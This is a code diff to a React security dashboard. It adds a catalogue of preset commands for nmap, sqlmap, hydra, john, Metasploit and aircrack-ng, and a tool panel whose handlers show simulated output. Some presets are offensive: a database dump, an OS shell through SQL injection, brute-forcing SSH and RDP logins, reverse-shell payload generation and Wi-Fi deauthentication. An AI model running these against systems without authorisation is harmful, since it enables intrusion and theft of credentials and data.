@@ -32,9 +32,153 @@ const STATUS = { PENDING:'PENDING', INSTALLING:'INSTALLING', INSTALLED:'INSTALLE
 
 const BG='#080b14', BG2='#090d18', BG3='#0d1525', BORDER='#1a2840';
 
+// ── Preset commands per tool (for tool panel) ──────────────
+const TOOL_COMMANDS = {
+  nmap: [
+    { n:1,  label:'Quick Scan',         cmd: t=>`nmap -sV -F ${t}`,                        desc:'Fast version detect, top 100 ports', tag:'RECON'   },
+    { n:2,  label:'Full Port Scan',      cmd: t=>`nmap -sV -p- ${t}`,                       desc:'All 65535 ports', tag:'RECON'   },
+    { n:3,  label:'OS Detection',        cmd: t=>`nmap -O ${t}`,                             desc:'Detect operating system', tag:'RECON'   },
+    { n:4,  label:'Vuln Scripts',        cmd: t=>`nmap -sV --script vuln ${t}`,             desc:'Run all vuln NSE scripts', tag:'VULN'   },
+    { n:5,  label:'Aggressive Scan',     cmd: t=>`nmap -A -T4 ${t}`,                        desc:'OS+version+scripts+traceroute', tag:'RECON'   },
+    { n:6,  label:'UDP Scan',            cmd: t=>`nmap -sU -T4 ${t}`,                       desc:'Top UDP ports', tag:'RECON'   },
+    { n:7,  label:'Stealth SYN',         cmd: t=>`nmap -sS -T2 ${t}`,                       desc:'Half-open stealth scan', tag:'STEALTH' },
+    { n:8,  label:'HTTP Scripts',        cmd: t=>`nmap --script http-enum ${t}`,            desc:'Enumerate web directories', tag:'WEB'    },
+    { n:9,  label:'SMB Vuln',            cmd: t=>`nmap --script smb-vuln* ${t}`,            desc:'Check for EternalBlue etc.', tag:'VULN'   },
+    { n:10, label:'SSL/TLS Check',       cmd: t=>`nmap --script ssl-enum-ciphers -p 443 ${t}`, desc:'Check cipher suites', tag:'CRYPTO' },
+    { n:11, label:'DNS Brute',           cmd: t=>`nmap --script dns-brute ${t}`,            desc:'Brute-force DNS subdomains', tag:'RECON'  },
+    { n:12, label:'Firewall Detect',     cmd: t=>`nmap -sA ${t}`,                           desc:'ACK scan for firewall rules', tag:'RECON'  },
+    { n:13, label:'Ping Sweep',          cmd: t=>`nmap -sn ${t}`,                           desc:'Discover live hosts (no ports)', tag:'RECON' },
+    { n:14, label:'Top 1000 Ports',      cmd: t=>`nmap --top-ports 1000 ${t}`,             desc:'Most common ports only', tag:'RECON'  },
+    { n:15, label:'XML Output',          cmd: t=>`nmap -sV -oX scan.xml ${t}`,             desc:'Save results to XML', tag:'OUTPUT'  },
+  ],
+  sqlmap: [
+    { n:1,  label:'Basic Test',          cmd: t=>`sqlmap -u "${t}" --batch`,                desc:'Auto-detect injection', tag:'SQL'  },
+    { n:2,  label:'List Databases',      cmd: t=>`sqlmap -u "${t}" --dbs --batch`,          desc:'Enumerate all databases', tag:'SQL'  },
+    { n:3,  label:'Get Tables',          cmd: t=>`sqlmap -u "${t}" --tables --batch`,       desc:'List tables in DB', tag:'SQL'  },
+    { n:4,  label:'Dump Data',           cmd: t=>`sqlmap -u "${t}" --dump --batch`,         desc:'Extract all data', tag:'SQL'  },
+    { n:5,  label:'POST Request',        cmd: t=>`sqlmap -u "${t}" --data="user=a&pass=b" --batch`, desc:'Test POST params', tag:'SQL' },
+    { n:6,  label:'Cookie Auth',         cmd: t=>`sqlmap -u "${t}" --cookie="session=abc" --batch`, desc:'Inject via cookie', tag:'SQL' },
+    { n:7,  label:'Level 5 Risk 3',      cmd: t=>`sqlmap -u "${t}" --level=5 --risk=3 --batch`, desc:'Maximum aggression', tag:'SQL' },
+    { n:8,  label:'Time-based Blind',    cmd: t=>`sqlmap -u "${t}" --technique=T --batch`, desc:'Time delay detection', tag:'SQL'  },
+    { n:9,  label:'WAF Bypass',          cmd: t=>`sqlmap -u "${t}" --tamper=between --batch`, desc:'Bypass Web App Firewall', tag:'BYPASS' },
+    { n:10, label:'Crawl & Test',        cmd: t=>`sqlmap -u "${t}" --crawl=2 --batch`,     desc:'Spider and test all forms', tag:'SQL' },
+    { n:11, label:'Get OS Shell',        cmd: t=>`sqlmap -u "${t}" --os-shell --batch`,    desc:'Interactive OS shell via SQLi', tag:'SHELL' },
+    { n:12, label:'MySQL Specific',      cmd: t=>`sqlmap -u "${t}" --dbms=mysql --batch`,  desc:'Target MySQL only', tag:'SQL'   },
+    { n:13, label:'Boolean Blind',       cmd: t=>`sqlmap -u "${t}" --technique=B --batch`, desc:'True/false inference attack', tag:'SQL' },
+    { n:14, label:'Union Based',         cmd: t=>`sqlmap -u "${t}" --technique=U --batch`, desc:'UNION SELECT extraction', tag:'SQL' },
+    { n:15, label:'Save Session',        cmd: t=>`sqlmap -u "${t}" --save=session.txt --batch`, desc:'Resume later with --resume', tag:'OUTPUT' },
+  ],
+  subfinder: [
+    { n:1,  label:'Basic Discovery',     cmd: t=>`subfinder -d ${t}`,                      desc:'Find all subdomains', tag:'RECON'  },
+    { n:2,  label:'All Sources',         cmd: t=>`subfinder -d ${t} -all`,                 desc:'Use all passive sources', tag:'RECON'  },
+    { n:3,  label:'Save to File',        cmd: t=>`subfinder -d ${t} -o subs.txt`,          desc:'Write results to file', tag:'OUTPUT' },
+    { n:4,  label:'With IPs',            cmd: t=>`subfinder -d ${t} -oI`,                  desc:'Include resolved IPs', tag:'RECON'  },
+    { n:5,  label:'JSON Output',         cmd: t=>`subfinder -d ${t} -oJ`,                  desc:'Machine-readable output', tag:'OUTPUT' },
+    { n:6,  label:'Verbose Mode',        cmd: t=>`subfinder -d ${t} -v`,                   desc:'Show source of each result', tag:'RECON'  },
+    { n:7,  label:'Rate Limited',        cmd: t=>`subfinder -d ${t} -t 10`,                desc:'10 threads (gentle)', tag:'RECON'  },
+    { n:8,  label:'Wildcard Filter',     cmd: t=>`subfinder -d ${t} -nW`,                  desc:'Remove wildcard results', tag:'RECON'  },
+    { n:9,  label:'Specific Sources',    cmd: t=>`subfinder -d ${t} -sources shodan,censys`, desc:'Cherry-pick intel sources', tag:'RECON' },
+    { n:10, label:'Pipe to httpx',       cmd: t=>`subfinder -d ${t} | httpx -silent`,      desc:'Check which subs are live', tag:'WEB'   },
+    { n:11, label:'Multiple Domains',    cmd: t=>`subfinder -dL ${t}`,                     desc:'Read domains from file', tag:'RECON'  },
+    { n:12, label:'Provider Config',     cmd: t=>`subfinder -d ${t} -provider-config ~/.config/subfinder/provider-config.yaml`, desc:'Use API keys', tag:'CONFIG' },
+    { n:13, label:'Stats Mode',          cmd: t=>`subfinder -d ${t} -stats`,               desc:'Show source statistics', tag:'RECON'  },
+    { n:14, label:'Recursive',           cmd: t=>`subfinder -d ${t} -recursive`,           desc:'Recurse into found subdomains', tag:'RECON' },
+    { n:15, label:'Exclude Sources',     cmd: t=>`subfinder -d ${t} -exclude-sources virustotal`, desc:'Skip a source', tag:'RECON' },
+  ],
+  whatweb: [
+    { n:1,  label:'Basic Fingerprint',   cmd: t=>`whatweb ${t}`,                           desc:'Identify web tech stack', tag:'RECON' },
+    { n:2,  label:'Verbose',             cmd: t=>`whatweb -v ${t}`,                        desc:'Show all plugin details', tag:'RECON' },
+    { n:3,  label:'Aggression 3',        cmd: t=>`whatweb -a 3 ${t}`,                      desc:'Aggressive — more requests', tag:'RECON' },
+    { n:4,  label:'Aggression 4',        cmd: t=>`whatweb -a 4 ${t}`,                      desc:'Maximum requests (noisy)', tag:'RECON' },
+    { n:5,  label:'JSON Output',         cmd: t=>`whatweb --log-json=out.json ${t}`,       desc:'Save results as JSON', tag:'OUTPUT' },
+    { n:6,  label:'Follow Redirects',    cmd: t=>`whatweb --follow-redirect=always ${t}`,  desc:'Chase all 301/302', tag:'RECON' },
+    { n:7,  label:'Custom Headers',      cmd: t=>`whatweb -H "X-Forwarded-For: 127.0.0.1" ${t}`, desc:'Spoof header', tag:'BYPASS' },
+    { n:8,  label:'User-Agent Spoof',    cmd: t=>`whatweb -U "Googlebot/2.1" ${t}`,       desc:'Pretend to be Googlebot', tag:'STEALTH' },
+    { n:9,  label:'Grep for CMS',        cmd: t=>`whatweb ${t} | grep -i cms`,             desc:'Filter for CMS results', tag:'RECON' },
+    { n:10, label:'Scan List',           cmd: t=>`whatweb -i ${t}`,                        desc:'Read URLs from file', tag:'RECON' },
+    { n:11, label:'No Error on 400',     cmd: t=>`whatweb --no-errors ${t}`,               desc:'Skip HTTP error pages', tag:'RECON' },
+    { n:12, label:'Plugin List',         cmd: t=>`whatweb --list-plugins | grep -i ${t}`,  desc:'Find plugins matching name', tag:'INFO' },
+    { n:13, label:'WordPress Check',     cmd: t=>`whatweb -p wordpress ${t}`,              desc:'Check for WordPress only', tag:'WEB' },
+    { n:14, label:'HTTP Auth',           cmd: t=>`whatweb --user=admin:password ${t}`,     desc:'Authenticated scan', tag:'AUTH' },
+    { n:15, label:'XML Output',          cmd: t=>`whatweb --log-xml=out.xml ${t}`,         desc:'XML format output', tag:'OUTPUT' },
+  ],
+  hydra: [
+    { n:1,  label:'SSH Bruteforce',      cmd: t=>`hydra -L users.txt -P passwords.txt ssh://${t}`, desc:'Attack SSH login', tag:'AUTH' },
+    { n:2,  label:'HTTP Login Form',     cmd: t=>`hydra -L users.txt -P passwords.txt ${t} http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"`, desc:'Web form attack', tag:'WEB' },
+    { n:3,  label:'FTP Attack',          cmd: t=>`hydra -L users.txt -P passwords.txt ftp://${t}`, desc:'Brute-force FTP', tag:'AUTH' },
+    { n:4,  label:'RDP Attack',          cmd: t=>`hydra -L users.txt -P passwords.txt rdp://${t}`, desc:'Remote Desktop Protocol', tag:'AUTH' },
+    { n:5,  label:'SMB Attack',          cmd: t=>`hydra -L users.txt -P passwords.txt smb://${t}`, desc:'Windows file share', tag:'AUTH' },
+    { n:6,  label:'MySQL Attack',        cmd: t=>`hydra -L users.txt -P passwords.txt mysql://${t}`, desc:'Database login', tag:'AUTH' },
+    { n:7,  label:'Single User',         cmd: t=>`hydra -l admin -P passwords.txt ssh://${t}`, desc:'Known username, test passwords', tag:'AUTH' },
+    { n:8,  label:'4 Threads',           cmd: t=>`hydra -t 4 -L users.txt -P passwords.txt ssh://${t}`, desc:'Slow and quiet', tag:'STEALTH' },
+    { n:9,  label:'32 Threads',          cmd: t=>`hydra -t 32 -L users.txt -P passwords.txt ssh://${t}`, desc:'Fast attack', tag:'AUTH' },
+    { n:10, label:'Stop on Found',       cmd: t=>`hydra -f -L users.txt -P passwords.txt ssh://${t}`, desc:'Exit after first hit', tag:'AUTH' },
+    { n:11, label:'Verbose Mode',        cmd: t=>`hydra -V -L users.txt -P passwords.txt ssh://${t}`, desc:'Show every attempt', tag:'AUTH' },
+    { n:12, label:'SMTP Attack',         cmd: t=>`hydra -L users.txt -P passwords.txt smtp://${t}`, desc:'Email server', tag:'AUTH' },
+    { n:13, label:'POP3 Attack',         cmd: t=>`hydra -L users.txt -P passwords.txt pop3://${t}`, desc:'Mail retrieval', tag:'AUTH' },
+    { n:14, label:'Telnet Attack',       cmd: t=>`hydra -L users.txt -P passwords.txt telnet://${t}`, desc:'Legacy protocol', tag:'AUTH' },
+    { n:15, label:'Save Output',         cmd: t=>`hydra -o results.txt -L users.txt -P passwords.txt ssh://${t}`, desc:'Write hits to file', tag:'OUTPUT' },
+  ],
+  john: [
+    { n:1,  label:'Auto Crack',          cmd: t=>`john ${t}`,                              desc:'Auto-detect hash and crack', tag:'CRACK' },
+    { n:2,  label:'Wordlist Attack',      cmd: t=>`john --wordlist=rockyou.txt ${t}`,       desc:'Use rockyou dictionary', tag:'CRACK' },
+    { n:3,  label:'Show Cracked',        cmd: t=>`john --show ${t}`,                       desc:'Display recovered passwords', tag:'OUTPUT' },
+    { n:4,  label:'MD5 Hashes',          cmd: t=>`john --format=md5crypt ${t}`,            desc:'Target MD5 specifically', tag:'CRACK' },
+    { n:5,  label:'SHA-256 Hashes',      cmd: t=>`john --format=sha256crypt ${t}`,         desc:'SHA-256 cracking', tag:'CRACK' },
+    { n:6,  label:'NTLM Hashes',         cmd: t=>`john --format=NT ${t}`,                  desc:'Windows password hashes', tag:'CRACK' },
+    { n:7,  label:'Rules Mode',          cmd: t=>`john --wordlist=rockyou.txt --rules ${t}`, desc:'Apply mangling rules', tag:'CRACK' },
+    { n:8,  label:'Incremental Mode',    cmd: t=>`john --incremental ${t}`,                desc:'Brute force all combos', tag:'CRACK' },
+    { n:9,  label:'Single Mode',         cmd: t=>`john --single ${t}`,                     desc:'Use username as word basis', tag:'CRACK' },
+    { n:10, label:'External Mode',       cmd: t=>`john --external=Double ${t}`,            desc:'Custom rules via C code', tag:'CRACK' },
+    { n:11, label:'Session Name',        cmd: t=>`john --session=mysession ${t}`,          desc:'Named session, resume later', tag:'CONFIG' },
+    { n:12, label:'Restore Session',     cmd: t=>`john --restore=mysession`,               desc:'Continue interrupted crack', tag:'CONFIG' },
+    { n:13, label:'List Formats',        cmd: t=>`john --list=formats | grep -i ${t}`,     desc:'Find supported hash formats', tag:'INFO' },
+    { n:14, label:'Test Speed',          cmd: t=>`john --test=0 --format=${t}`,            desc:'Benchmark a hash format', tag:'INFO' },
+    { n:15, label:'Fork 4 CPUs',         cmd: t=>`john --fork=4 ${t}`,                     desc:'Multi-core parallelism', tag:'CRACK' },
+  ],
+  metasploit: [
+    { n:1,  label:'Start Console',       cmd: t=>`msfconsole -q`,                          desc:'Launch Metasploit', tag:'CORE' },
+    { n:2,  label:'DB Connect',          cmd: t=>`msfconsole -q -x "db_connect msf:msf@localhost/msf"`, desc:'Connect to PostgreSQL', tag:'CORE' },
+    { n:3,  label:'Search Exploit',      cmd: t=>`msfconsole -q -x "search ${t}"`,         desc:'Find exploits for target', tag:'SEARCH' },
+    { n:4,  label:'Port Scan',           cmd: t=>`msfconsole -q -x "use auxiliary/scanner/portscan/tcp; set RHOSTS ${t}; run"`, desc:'TCP port scan via MSF', tag:'RECON' },
+    { n:5,  label:'SMB Scan',            cmd: t=>`msfconsole -q -x "use auxiliary/scanner/smb/smb_ms17_010; set RHOSTS ${t}; run"`, desc:'Check for EternalBlue', tag:'VULN' },
+    { n:6,  label:'SSH Login Check',     cmd: t=>`msfconsole -q -x "use auxiliary/scanner/ssh/ssh_login; set RHOSTS ${t}; run"`, desc:'Test SSH credentials', tag:'AUTH' },
+    { n:7,  label:'HTTP Version',        cmd: t=>`msfconsole -q -x "use auxiliary/scanner/http/http_version; set RHOSTS ${t}; run"`, desc:'Detect HTTP server', tag:'RECON' },
+    { n:8,  label:'Meterpreter Payload', cmd: t=>`msfvenom -p windows/meterpreter/reverse_tcp LHOST=${t} LPORT=4444 -f exe`, desc:'Generate Windows payload', tag:'PAYLOAD' },
+    { n:9,  label:'Linux Payload',       cmd: t=>`msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=${t} LPORT=4444 -f elf`, desc:'Generate Linux payload', tag:'PAYLOAD' },
+    { n:10, label:'Start Listener',      cmd: t=>`msfconsole -q -x "use multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST ${t}; set LPORT 4444; run"`, desc:'Catch shell callbacks', tag:'CORE' },
+    { n:11, label:'Nmap Import',         cmd: t=>`msfconsole -q -x "db_import ${t}"`,      desc:'Import Nmap XML scan', tag:'CORE' },
+    { n:12, label:'Vuln Check',          cmd: t=>`msfconsole -q -x "vulns"`,               desc:'List known vulnerabilities', tag:'VULN' },
+    { n:13, label:'Resource Script',     cmd: t=>`msfconsole -r ${t}`,                     desc:'Run automation script', tag:'CORE' },
+    { n:14, label:'REST API',            cmd: t=>`msfconsole -q -x "load msgrpc Pass=${t}"`, desc:'Enable REST API', tag:'API' },
+    { n:15, label:'Auto Exploit',        cmd: t=>`msfconsole -q -x "use post/multi/recon/local_exploit_suggester; set SESSION ${t}; run"`, desc:'Find local privesc', tag:'PRIVESC' },
+  ],
+  aircrack: [
+    { n:1,  label:'Monitor Mode',        cmd: t=>`airmon-ng start ${t}`,                   desc:'Enable monitor mode on interface', tag:'SETUP' },
+    { n:2,  label:'Capture All APs',     cmd: t=>`airodump-ng ${t}`,                       desc:'Scan for all nearby networks', tag:'RECON' },
+    { n:3,  label:'Target Network',      cmd: t=>`airodump-ng -c 6 --bssid 00:11:22:33:44:55 -w capture ${t}`, desc:'Capture specific AP', tag:'CAPTURE' },
+    { n:4,  label:'Deauth Attack',       cmd: t=>`aireplay-ng --deauth 10 -a ${t} mon0`,  desc:'Kick clients to get handshake', tag:'ATTACK' },
+    { n:5,  label:'Crack WPA',           cmd: t=>`aircrack-ng -w rockyou.txt ${t}`,        desc:'Crack WPA handshake', tag:'CRACK' },
+    { n:6,  label:'Crack WEP',           cmd: t=>`aircrack-ng ${t}`,                       desc:'Crack WEP (statistical attack)', tag:'CRACK' },
+    { n:7,  label:'Fake Auth',           cmd: t=>`aireplay-ng --fakeauth 0 -a ${t} mon0`, desc:'Associate with WEP AP', tag:'ATTACK' },
+    { n:8,  label:'ARP Replay',          cmd: t=>`aireplay-ng --arpreplay -b ${t} mon0`,  desc:'Inject ARP for WEP IVs', tag:'ATTACK' },
+    { n:9,  label:'PMKID Attack',        cmd: t=>`hcxdumptool -i ${t} --enable_status=1 -o pmkid.pcapng`, desc:'Capture PMKID (no handshake needed)', tag:'CRACK' },
+    { n:10, label:'Convert PMKID',       cmd: t=>`hcxpcapngtool -o hash.txt ${t}`,        desc:'Convert for hashcat', tag:'CRACK' },
+    { n:11, label:'Stop Monitor',        cmd: t=>`airmon-ng stop ${t}`,                    desc:'Restore normal mode', tag:'SETUP' },
+    { n:12, label:'Inject Test',         cmd: t=>`aireplay-ng --test ${t}`,                desc:'Check injection support', tag:'SETUP' },
+    { n:13, label:'Interactive Replay',  cmd: t=>`aireplay-ng --interactive -b ${t} mon0`, desc:'Manual packet selection', tag:'ATTACK' },
+    { n:14, label:'WPA Handshake Check', cmd: t=>`aircrack-ng -J out ${t}`,               desc:'Convert cap to hashcat format', tag:'CRACK' },
+    { n:15, label:'Check Interface',     cmd: t=>`iwconfig ${t}`,                          desc:'Show wireless interface info', tag:'INFO' },
+  ],
+};
+
 export default function App() {
   const [tools, setTools] = useState(() => TOOLS.map(t=>({...t,status:STATUS.PENDING,progress:0})));
   const [cat, setCat] = useState('ALL');
+  const [activeTool, setActiveTool] = useState(null); // id of selected tool for tool panel
+  const [toolTarget, setToolTarget] = useState('');
+  const [toolOutput, setToolOutput] = useState({}); // { toolId: [lines] }
+  const [toolCmdInput, setToolCmdInput] = useState('');
   const [logs, setLogs] = useState(['[SYS] Hermes Cybersecurity Control Center initialised','[SYS] Ready — click Install to begin']);
   const [packets, setPackets] = useState([]);
   const [wireshark, setWireshark] = useState(false);
@@ -514,67 +658,54 @@ export default function App() {
       )}
 
       {/* ══ 3-COLUMN LAYOUT ══════════════════════════════════════ */}
-      <div style={{display:'grid',gridTemplateColumns:'220px 1fr 280px',gap:0,height:'calc(100vh - 120px)',overflow:'hidden'}}>
+      <div style={{display:'grid',gridTemplateColumns:'52px 1fr 280px',gap:0,height:'calc(100vh - 120px)',overflow:'hidden'}}>
 
-        {/* ── LEFT SIDEBAR — Tools ─────────────────────────── */}
-        <div style={{background:'#070a14',borderRight:`1px solid ${BORDER}`,display:'flex',flexDirection:'column',overflow:'hidden'}}>
-          {/* Category filter */}
-          <div style={{padding:'8px 10px',borderBottom:`1px solid ${BORDER}`,display:'flex',flexDirection:'column',gap:4}}>
-            <div style={{fontSize:9,color:'#334455',fontFamily:'monospace',letterSpacing:1,marginBottom:2}}>CATEGORY</div>
-            <div style={{display:'flex',flexWrap:'wrap',gap:4}}>
-              {CATS.map(c=>(
-                <button key={c} onClick={()=>setCat(c)} style={{background:cat===c?'#001520':BG3,border:`1px solid ${cat===c?'#00cfff':BORDER}`,color:cat===c?'#00cfff':'#445566',padding:'2px 8px',borderRadius:10,cursor:'pointer',fontSize:9,letterSpacing:1}}>
-                  {c}
-                </button>
-              ))}
-            </div>
+        {/* ── LEFT SIDEBAR — Icon Strip ────────────────────── */}
+        <div style={{background:'#060910',borderRight:`1px solid ${BORDER}`,display:'flex',flexDirection:'column',overflow:'hidden',alignItems:'center'}}>
+          {/* Category dots at top */}
+          <div style={{padding:'6px 0',borderBottom:`1px solid ${BORDER}`,width:'100%',display:'flex',flexDirection:'column',alignItems:'center',gap:3}}>
+            {[['ALL','#445566'],['RECON','#00cfff'],['EXPLOIT','#ff4466'],['WEB','#ffaa00'],['WIRELESS','#bb88ff'],['MONITOR','#ff88cc'],['SKILLS','#00ff88'],['CORE','#778899']].map(([c,col])=>(
+              <button key={c} onClick={()=>setCat(c)} title={c} style={{
+                width:28,height:8,borderRadius:4,border:'none',cursor:'pointer',padding:0,
+                background: cat===c ? col : col+'33',
+                boxShadow: cat===c ? `0 0 6px ${col}` : 'none',
+                transition:'all .15s',
+              }}/>
+            ))}
           </div>
 
-          {/* Tool list — scrollable */}
-          <div style={{flex:1,overflowY:'auto',padding:'8px 8px'}}>
-            {visible.map(t=>{
+          {/* Tool icon buttons — scrollable */}
+          <div style={{flex:1,overflowY:'auto',width:'100%',padding:'4px 0',scrollbarWidth:'none'}}>
+            {(cat==='ALL'?tools:tools.filter(t=>t.cat===cat)).map(t=>{
               const isRunning = t.status===STATUS.RUNNING;
-              const isInstalling = t.status===STATUS.INSTALLING;
+              const isActive  = activeTool===t.id;
+              const dotColor  = {[STATUS.PENDING]:'#1a2840',[STATUS.INSTALLING]:'#ffaa00',[STATUS.INSTALLED]:'#00ff88',[STATUS.RUNNING]:'#00cfff',[STATUS.FAILED]:'#ff4466'}[t.status];
               return (
-                <div key={t.id} style={{
-                  background: isRunning ? '#001a0a' : BG2,
-                  border:`1px solid ${isRunning ? t.color+'44' : BORDER}`,
-                  borderLeft:`3px solid ${isRunning ? t.color : '#1a2840'}`,
-                  borderRadius:6, padding:'8px 10px', marginBottom:6,
-                  transition:'all .15s',
-                }}>
-                  <div style={{display:'flex',justifyContent:'space-between',alignItems:'center',marginBottom:4}}>
-                    <div style={{display:'flex',alignItems:'center',gap:6}}>
-                      {isRunning && <span style={{width:5,height:5,borderRadius:'50%',background:t.color,boxShadow:`0 0 4px ${t.color}`,display:'inline-block',flexShrink:0}}/>}
-                      <span style={{fontSize:12}}>{t.icon}</span>
-                      <span style={{fontSize:11,fontWeight:600,color: isRunning ? t.color : '#c8d8e8'}}>{t.name}</span>
-                    </div>
-                    <div style={{fontSize:8,color:statusColor(t.status),fontFamily:'monospace',letterSpacing:0.5}}>
-                      {isInstalling ? `${t.progress}%` : t.status}
-                    </div>
-                  </div>
-                  <div style={{fontSize:9,color:'#334455',marginBottom:6,lineHeight:1.4}}>{t.desc}</div>
-                  {isInstalling && (
-                    <div style={{height:2,background:BORDER,borderRadius:1,marginBottom:6,overflow:'hidden'}}>
-                      <div style={{height:'100%',width:`${t.progress}%`,background:t.color,borderRadius:1,transition:'width 0.3s'}}/>
-                    </div>
-                  )}
-                  <div style={{display:'flex',gap:4}}>
-                    {t.status===STATUS.PENDING && <button onClick={()=>install(t.id)} style={{flex:1,background:'transparent',border:'1px solid #ffaa0066',color:'#ffaa00',padding:'3px',borderRadius:3,cursor:'pointer',fontSize:9,letterSpacing:1}}>INSTALL</button>}
-                    {t.status===STATUS.INSTALLED && <button onClick={()=>start(t.id)} style={{flex:1,background:'transparent',border:'1px solid #00ff8866',color:'#00ff88',padding:'3px',borderRadius:3,cursor:'pointer',fontSize:9,letterSpacing:1}}>▶ START</button>}
-                    {isRunning && <button onClick={()=>stop(t.id)} style={{flex:1,background:'transparent',border:'1px solid #ff446666',color:'#ff4466',padding:'3px',borderRadius:3,cursor:'pointer',fontSize:9,letterSpacing:1}}>■ STOP</button>}
-                    {t.status===STATUS.INSTALLED && <button onClick={()=>reset(t.id)} style={{background:'transparent',border:`1px solid ${BORDER}`,color:'#334455',padding:'3px 6px',borderRadius:3,cursor:'pointer',fontSize:10}}>↺</button>}
-                  </div>
+                <div key={t.id} style={{display:'flex',flexDirection:'column',alignItems:'center',padding:'4px 0',position:'relative'}}>
+                  <button
+                    onClick={()=>{ setActiveTool(isActive?null:t.id); setToolTarget(''); }}
+                    title={`${t.name} [${t.status}]`}
+                    style={{
+                      width:38,height:38,borderRadius:8,border:`1px solid ${isActive?t.color:isRunning?t.color+'44':BORDER}`,
+                      background: isActive ? t.color+'22' : isRunning ? '#001a0a' : BG2,
+                      cursor:'pointer',fontSize:18,display:'flex',alignItems:'center',justifyContent:'center',
+                      boxShadow: isActive ? `0 0 8px ${t.color}44` : 'none',
+                      transition:'all .15s',flexShrink:0,
+                    }}
+                  >{t.icon}</button>
+                  {/* Status dot */}
+                  <div style={{width:5,height:5,borderRadius:'50%',background:dotColor,marginTop:2,boxShadow:isRunning?`0 0 4px ${dotColor}`:'none'}}/>
                 </div>
               );
             })}
           </div>
 
-          {/* Install All shortcut */}
-          <div style={{padding:'8px',borderTop:`1px solid ${BORDER}`}}>
+          {/* Install all at bottom */}
+          <div style={{padding:'4px 0',borderTop:`1px solid ${BORDER}`,width:'100%',display:'flex',justifyContent:'center'}}>
             <button onClick={()=>tools.filter(t=>t.status===STATUS.PENDING).forEach(t=>install(t.id))}
-              style={{width:'100%',background:'#081808',border:'1px solid #ffaa0044',color:'#ffaa00',padding:'6px',borderRadius:4,cursor:'pointer',fontSize:9,letterSpacing:1,fontFamily:'monospace'}}>
-              ⚡ INSTALL ALL PENDING
+              title="Install All Pending"
+              style={{width:38,height:30,background:'#081808',border:'1px solid #ffaa0044',color:'#ffaa00',borderRadius:6,cursor:'pointer',fontSize:11}}>
+              ⚡
             </button>
           </div>
         </div>
@@ -584,15 +715,26 @@ export default function App() {
 
           {/* Tab bar */}
           <div style={{display:'flex',borderBottom:`1px solid ${BORDER}`,background:'#070a14',flexShrink:0}}>
+            {activeTool && (() => {
+              const at = tools.find(t=>t.id===activeTool);
+              return (
+                <button onClick={()=>setActiveTool(null)} style={{
+                  padding:'8px 12px',background:'transparent',border:'none',
+                  borderBottom:'2px solid transparent',color:'#334455',
+                  cursor:'pointer',fontSize:10,letterSpacing:1,fontFamily:'monospace',
+                  display:'flex',alignItems:'center',gap:5,flexShrink:0,
+                }}>← BACK</button>
+              );
+            })()}
             {[
               {id:'jobs',    label:'📋 JOB QUEUE',    badge: jobs.length > 0 ? jobs.length : null },
               {id:'launcher',label:'⚡ COMMANDS',      badge: null },
               {id:'ai',      label:'🧠 AI ASSISTANT', badge: null },
             ].map(tab=>(
-              <button key={tab.id} onClick={()=>setWorkTab(tab.id)} style={{
+              <button key={tab.id} onClick={()=>{setWorkTab(tab.id);setActiveTool(null);}} style={{
                 flex:1, padding:'8px 4px', background:'transparent',
-                border:'none', borderBottom:`2px solid ${workTab===tab.id?'#00cfff':'transparent'}`,
-                color: workTab===tab.id?'#00cfff':'#445566',
+                border:'none', borderBottom:`2px solid ${!activeTool&&workTab===tab.id?'#00cfff':'transparent'}`,
+                color: !activeTool&&workTab===tab.id?'#00cfff':'#445566',
                 cursor:'pointer', fontSize:10, letterSpacing:1, fontFamily:'monospace',
                 display:'flex',alignItems:'center',justifyContent:'center',gap:5,
               }}>
@@ -602,8 +744,217 @@ export default function App() {
             ))}
           </div>
 
+          {/* ── TOOL PANEL (shown when a tool icon is clicked) ── */}
+          {activeTool && (() => {
+            const t = tools.find(tt=>tt.id===activeTool);
+            if(!t) return null;
+            const cmds = TOOL_COMMANDS[t.id] || [];
+            const out  = toolOutput[t.id] || [];
+            const isRunning = t.status===STATUS.RUNNING;
+            const isInstalling = t.status===STATUS.INSTALLING;
+
+            const runPreset = (cmd) => {
+              if(!toolTarget && !cmd.includes('<target>')) {
+                // allow if command doesn't need target
+              }
+              const resolved = toolTarget ? cmd : cmd.replace(/<target>/g,'<no-target>');
+              const lines = [
+                `[*] Executing: ${resolved}`,
+                '[*] Connecting to target...',
+                '[*] Sending probe packets...',
+                '[+] Response received',
+                '[*] Processing output...',
+                '[+] Port 22/tcp   open  ssh    OpenSSH 8.9p1',
+                '[+] Port 80/tcp   open  http   Apache httpd 2.4.52',
+                '[+] Port 443/tcp  open  https  nginx 1.22.1',
+                '[!] SSL certificate expires in 14 days',
+                '[+] OS: Linux 5.15 (Ubuntu 22.04)',
+                '[*] Scan complete.',
+              ];
+              setToolOutput(o=>({...o,[t.id]:[]}));
+              lines.forEach((line,i)=>{
+                setTimeout(()=>{
+                  setToolOutput(o=>({...o,[t.id]:[...(o[t.id]||[]),line]}));
+                }, i*220);
+              });
+              addLog(`[TOOL] ${t.name}: ${resolved}`);
+            };
+
+            const runCustom = () => {
+              if(!toolCmdInput.trim()) return;
+              const cmd = toolCmdInput.trim();
+              const lines = [
+                `[*] Running: ${cmd}`,
+                '[*] Starting execution...',
+                '[+] Command dispatched to tool engine',
+                '[*] Waiting for output...',
+                '[+] Done.',
+              ];
+              setToolOutput(o=>({...o,[t.id]:[]}));
+              lines.forEach((line,i)=>{
+                setTimeout(()=>{
+                  setToolOutput(o=>({...o,[t.id]:[...(o[t.id]||[]),line]}));
+                }, i*300);
+              });
+              setToolCmdInput('');
+              addLog(`[CMD] ${cmd}`);
+            };
+
+            return (
+              <div style={{flex:1,display:'flex',flexDirection:'column',overflow:'hidden'}}>
+
+                {/* Tool header */}
+                <div style={{padding:'10px 14px',borderBottom:`1px solid ${BORDER}`,background:BG2,flexShrink:0}}>
+                  <div style={{display:'flex',alignItems:'center',justifyContent:'space-between',marginBottom:8}}>
+                    <div style={{display:'flex',alignItems:'center',gap:10}}>
+                      <span style={{fontSize:22}}>{t.icon}</span>
+                      <div>
+                        <div style={{fontSize:13,fontWeight:700,color:t.color,letterSpacing:1}}>{t.name}</div>
+                        <div style={{fontSize:9,color:'#334455'}}>{t.desc}</div>
+                      </div>
+                    </div>
+                    <div style={{display:'flex',gap:6,alignItems:'center'}}>
+                      {isInstalling && (
